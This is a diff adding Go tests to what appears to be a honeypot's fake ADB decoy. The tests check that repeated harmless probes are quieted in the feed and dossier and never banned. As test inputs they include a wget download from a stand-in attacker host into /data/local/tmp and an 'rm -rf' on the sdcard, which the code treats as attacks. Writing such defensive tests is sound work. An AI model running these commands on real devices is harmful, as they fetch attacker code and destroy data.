@@ -2,6 +2,7 @@ package main
 
 import (
 	"encoding/json"
+	"fmt"
 	"slices"
 	"strings"
 	"testing"
@@ -140,5 +141,71 @@ func TestDropLabelPayloads(t *testing.T) {
 		if !slices.Equal(p.Payloads, c.left) || len(p.Timeline) != c.beats {
 			t.Errorf("%s: %v, %d beats", name, p.Payloads, len(p.Timeline))
 		}
+	}
+}
+
+// A bot that only asks, over and over, must not fill the feed and the dossier.
+func TestADBRepeatedChecksGoQuiet(t *testing.T) {
+	b := testBrain(t)
+	b.cfg.LureBan = true
+	const ip = "3.4.5.20"
+	for range 50 {
+		adbRun(b, ip, "exec", "echo hello")
+	}
+	feed := func(what string) (n int) {
+		for _, e := range b.S.Feed {
+			if e.IP == ip && strings.Contains(e.Msg, what) {
+				n++
+			}
+		}
+		return n
+	}
+	b.mu.Lock()
+	p, d := b.S.Profiles[ip], b.S.Decoys["adb"]
+	if n := feed("echo hello"); n != adbSameMax {
+		t.Errorf("%d lines in the feed, want %d", n, adbSameMax)
+	}
+	if p.Cmds != adbSameMax || d.Big != adbSameMax || len(d.Recent) != adbSameMax {
+		t.Errorf("commands %d, tile %d with %d listed, want %d", p.Cmds, d.Big, len(d.Recent), adbSameMax)
+	}
+	if d.Hits != 50 {
+		t.Errorf("%d hits, want all 50 counted", d.Hits)
+	}
+	b.mu.Unlock()
+	adbRun(b, ip, "exec", "id") // another question is news
+	adbRun(b, "3.4.5.21", "exec", "echo hello")
+	b.mu.Lock()
+	if feed("fake ADB: id") != 1 || b.S.Profiles["3.4.5.21"].Cmds != 1 {
+		t.Error("a new command, or another address, was kept quiet")
+	}
+	b.mu.Unlock()
+	if n := adbBans(b); n != 0 {
+		t.Errorf("banned for asking (%d)", n)
+	}
+	adbRun(b, ip, "exec", "wget http://evil.example/a -O /data/local/tmp/a")
+	waitFor(t, func() bool { return adbBans(b) == 1 })
+}
+
+func TestADBQuiet(t *testing.T) {
+	b := testBrain(t)
+	t0 := time.Date(2026, 12, 29, 10, 0, 0, 0, time.UTC)
+	for i := range adbChecksMax + 5 { // never the same twice
+		if got, want := b.adbQuiet(t0, "3.4.5.22", fmt.Sprint("echo ", i)), i >= adbChecksMax; got != want {
+			t.Fatalf("check %d: quiet %v, want %v", i+1, got, want)
+		}
+	}
+	for range 40 {
+		if b.adbQuiet(t0, "3.4.5.22", "rm -rf /sdcard/x") {
+			t.Fatal("a command that does something was kept quiet")
+		}
+	}
+	if b.adbQuiet(t0.Add(24*time.Hour), "3.4.5.22", "echo 1") {
+		t.Error("still quiet a day later")
+	}
+	for i := range adbAskersMax + 50 {
+		b.adbQuiet(t0.Add(48*time.Hour), fmt.Sprint("ip", i), "id")
+	}
+	if n := len(b.adbAsked); n > adbAskersMax {
+		t.Errorf("%d addresses remembered, want at most %d", n, adbAskersMax)
 	}
 }
